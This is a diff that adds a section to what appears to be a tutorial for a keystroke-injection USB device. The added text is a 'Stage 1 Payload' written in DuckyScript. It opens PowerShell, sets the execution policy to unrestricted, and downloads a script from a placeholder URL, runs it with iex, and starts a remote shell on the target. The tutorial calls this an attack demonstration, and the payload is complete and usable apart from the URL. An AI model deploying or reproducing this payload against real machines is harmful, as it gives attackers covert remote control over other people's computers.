@@ -140,7 +140,32 @@ Mode                 LastWriteTime         Length Name
 ```
 
 ## 6. Automating with a Stage 1 Payload
---- Coming Soon ---
+Now that you have the basics of HIDX Stealth Link working, lets replace all the manual setup on the Target with a payload. This will be our "Stage 1 Payload" that starts the entire attack demonstration. 
+
+First, you will need to host the .ps1 file on a publicly accessible URL. Update the example payload below where it says `<URL HERE>`
+
+
+```
+REM       HIDX_Stealth_Link_Remote_Access_PoC_IEX
+REM       Version 1.0
+REM       OS: Windows
+REM       Author: 0iphor13
+REM       Requirements: Firmware Version 3.0, Universal Python Listener, Activated HIDX
+
+REM       HID based remote shell, executed via powershell.
+
+REM Define Keymap below
+DUCKY_LANG de
+DELAY 2000
+GUI r
+DELAY 200
+STRINGLN powershell
+DELAY 1000
+REM Calling HIDX poc via Invoke-Webrequest and execute it via Invoke-Expression
+STRINGLN set-executionpolicy -executionpolicy unrestricted -confirm $false
+STRINGLN iwr -UseBasicParsing -Uri "<URL HERE>" | iex;HIDXShell
+```
 
 ## 7. Embedding into an Air-Gap-Ready Payload
+Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. 
 --- Coming Soon ---
